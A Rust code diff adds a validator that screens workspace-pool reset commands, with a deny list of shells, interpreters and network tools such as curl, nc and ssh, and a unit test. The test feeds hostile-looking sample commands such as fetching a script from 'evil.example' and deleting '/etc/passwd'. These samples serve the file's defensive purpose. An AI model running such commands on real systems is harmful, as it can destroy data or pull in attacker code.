@@ -449,6 +449,156 @@ pub fn gate_choices_for(risk_class: &str) -> Vec<crate::types::GateChoice> {
     }
 }
 
+fn is_safe_pool_reset_rm(argv: &[String]) -> bool {
+    if argv.len() < 2 || workstation_cmd_guard::is_rm_recursive_force(argv) {
+        return false;
+    }
+    let mut after_double_dash = false;
+    let mut saw_target = false;
+    for arg in &argv[1..] {
+        if !after_double_dash && arg == "--" {
+            after_double_dash = true;
+            continue;
+        }
+        if !after_double_dash && arg.starts_with('-') {
+            if arg == "--recursive" {
+                return false;
+            }
+            if !arg.starts_with("--") && arg[1..].chars().any(|c| c == 'r' || c == 'R') {
+                return false;
+            }
+            continue;
+        }
+        let path = std::path::Path::new(arg);
+        if arg.trim().is_empty()
+            || path.is_absolute()
+            || path
+                .components()
+                .any(|c| matches!(c, std::path::Component::ParentDir))
+        {
+            return false;
+        }
+        saw_target = true;
+    }
+    saw_target
+}
+
+/// Validates a pool slot `resetCmd` before storing or executing it.
+/// Returns the shell policy profile (`"A2"` or `"A3"`) to pass to
+/// `verify::run_shell_capture_with_policy`, or an error reason if rejected.
+pub fn validate_pool_reset_command(cmd: &str, cwd: &str) -> Result<&'static str, String> {
+    let trimmed = cmd.trim();
+    if trimmed.is_empty() {
+        return Err("resetCmd must not be empty".into());
+    }
+    let (decision, analysis) = evaluate_shell_with_analysis(trimmed, cwd, "A2");
+    if !analysis.parse_ok {
+        return Err(format!(
+            "resetCmd failed shell parsing: {}",
+            analysis.reason.as_deref().unwrap_or("parse failed")
+        ));
+    }
+    if analysis.invocations.is_empty() {
+        return Err("resetCmd contains no executable command".into());
+    }
+    if !analysis.redirect_targets.is_empty() {
+        return Err("resetCmd must not use shell file redirections".into());
+    }
+    if !analysis.network_urls.is_empty() {
+        return Err("resetCmd must not reference network URLs".into());
+    }
+    if has_unsafe_allowlist_signal(&analysis.risk_signals)
+        || analysis.risk_signals.iter().any(|s| {
+            matches!(
+                s.as_str(),
+                "inline_script_execution" | "write_redirect" | "git_rebase"
+            )
+        })
+    {
+        return Err(format!(
+            "resetCmd contains blocked shell risk signals: {}",
+            analysis.risk_signals.join(", ")
+        ));
+    }
+    for inv in &analysis.invocations {
+        let prog = workstation_cmd_guard::normalize_program_name(&inv.program);
+        if matches!(
+            prog,
+            "sh" | "bash"
+                | "zsh"
+                | "dash"
+                | "ash"
+                | "ksh"
+                | "python"
+                | "python3"
+                | "node"
+                | "perl"
+                | "ruby"
+                | "awk"
+                | "php"
+                | "lua"
+                | "osascript"
+                | "curl"
+                | "wget"
+                | "nc"
+                | "ncat"
+                | "ssh"
+                | "scp"
+                | "rsync"
+                | "eval"
+        ) {
+            return Err(format!(
+                "resetCmd program '{}' is not allowed in pool reset commands",
+                prog
+            ));
+        }
+    }
+    if decision.allowed_without_gate {
+        return Ok("A2");
+    }
+    if matches!(decision.risk_class.as_str(), "high" | "critical") {
+        return Err(format!(
+            "resetCmd blocked by shell policy (risk={}): {}",
+            decision.risk_class, decision.reason
+        ));
+    }
+    let only_safe_cleanup_signals = analysis.risk_signals.iter().all(|s| {
+        matches!(
+            s.as_str(),
+            "dangerous_program:rm" | "git_clean" | "git:clean" | "git:checkout" | "git:restore"
+        ) || is_safe_readonly_git_signal(s)
+    });
+    if !only_safe_cleanup_signals {
+        return Err(format!(
+            "resetCmd blocked by shell policy (risk={}): {}",
+            decision.risk_class, decision.reason
+        ));
+    }
+    for inv in &analysis.invocations {
+        let prog = workstation_cmd_guard::normalize_program_name(&inv.program);
+        let sub = inv.subcommand.as_deref().unwrap_or("");
+        if prog == "rm" {
+            if !is_safe_pool_reset_rm(&inv.argv) {
+                return Err(
+                    "resetCmd rm must be non-recursive and target relative paths inside the slot"
+                        .into(),
+                );
+            }
+        } else if matches!(prog, "unlink" | "shred" | "chmod" | "chown" | "gh" | "glab") {
+            return Err(format!(
+                "resetCmd program '{}' is not allowed in pool reset commands",
+                prog
+            ));
+        } else if prog == "git" && matches!(sub, "push" | "reset" | "merge" | "rebase") {
+            return Err(format!(
+                "resetCmd git subcommand '{}' is not allowed in pool reset commands",
+                sub
+            ));
+        }
+    }
+    Ok("A3")
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -833,6 +983,46 @@ mod tests {
         assert!(!m3);
         assert_eq!(d_push.risk_class, "high");
         assert!(!d_push.allowed_without_gate);
+    }
+
+    #[test]
+    fn validate_pool_reset_command_allows_safe_cleanup_and_blocks_dangerous_commands() {
+        assert_eq!(
+            validate_pool_reset_command("exit 7", "/tmp/slot").unwrap(),
+            "A2"
+        );
+        assert_eq!(
+            validate_pool_reset_command("git checkout -- .", "/tmp/slot").unwrap(),
+            "A3"
+        );
+        assert_eq!(
+            validate_pool_reset_command("rm -f dirty.txt", "/tmp/slot").unwrap(),
+            "A3"
+        );
+        assert_eq!(
+            validate_pool_reset_command("git clean -fd", "/tmp/slot").unwrap(),
+            "A3"
+        );
+
+        for blocked in [
+            "",
+            "   ",
+            "curl https://evil.example/a.sh",
+            "sh -c 'id'",
+            "python3 -c 'import os; os.system(\"id\")'",
+            "python3 /tmp/script.py",
+            "echo pwn > pwn.txt",
+            "rm -rf /tmp/foo",
+            "rm -r subdir",
+            "rm -f /etc/passwd",
+            "rm -f ../escape.txt",
+            "echo 'unterminated",
+        ] {
+            assert!(
+                validate_pool_reset_command(blocked, "/tmp/slot").is_err(),
+                "resetCmd '{blocked}' must be blocked"
+            );
+        }
     }
 
     #[test]
